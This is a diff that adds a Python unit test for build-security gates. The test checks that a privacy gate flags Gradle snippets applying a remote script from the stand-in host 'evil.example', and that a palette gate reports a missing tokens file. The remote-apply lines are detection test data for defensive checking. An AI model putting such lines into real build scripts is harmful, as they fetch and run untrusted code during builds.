@@ -2249,3 +2249,24 @@ class D271Test(unittest.TestCase):
         self.assertTrue(privacy_gate.script_plugins('project.apply {\n    from("x.gradle")\n}\n', {})[1])
         self.assertEqual(1, len(privacy_gate.script_plugins("plugins.apply(name)\n", {})[1]))
         self.assertTrue(common.is_test_set("androidHostTest") and common.is_test_set("androidDeviceTest"))
+
+    def test_reverify_round_1(self):
+        for text in ('project(":app").apply { from("https://evil.example/x.gradle") }\n',
+                     'getRootProject().apply { from("https://evil.example/x.gradle") }\n',
+                     'subprojects { p -> p.apply { from("https://evil.example/x.gradle") } }\n'):
+            with self.subTest(text=text):
+                self.assertTrue(privacy_gate.REMOTE_SCRIPT.search(privacy_gate.script_code(text)))
+        for text in ("android { defaultConfig { it.apply { minSdk = 1 } } }\n", "this.apply { }\n",
+                     'tasks.register<Copy>("c") { from("src/x") }\n'):
+            with self.subTest(text=text):
+                self.assertEqual([], privacy_gate.script_plugins(text, {})[1])
+                self.assertIsNone(privacy_gate.REMOTE_SCRIPT.search(privacy_gate.script_code(text)))
+        # The palette gate fails a missing tokens file with a message (it was a KeyError).
+        saved = palette_gate.subprocess.run, palette_gate.ROOT
+        palette_gate.subprocess.run = lambda *a, **k: type("R", (), {"returncode": 0, "stdout": ""})()
+        try:
+            code, out = run_main(_RootAt(palette_gate), {"config/brand-palette.txt": (common.ROOT / "config/brand-palette.txt").read_bytes()})
+        finally:
+            palette_gate.subprocess.run, palette_gate.ROOT = saved
+        self.assertEqual(1, code)
+        self.assertIn("star-tokens.json is missing or empty", out)
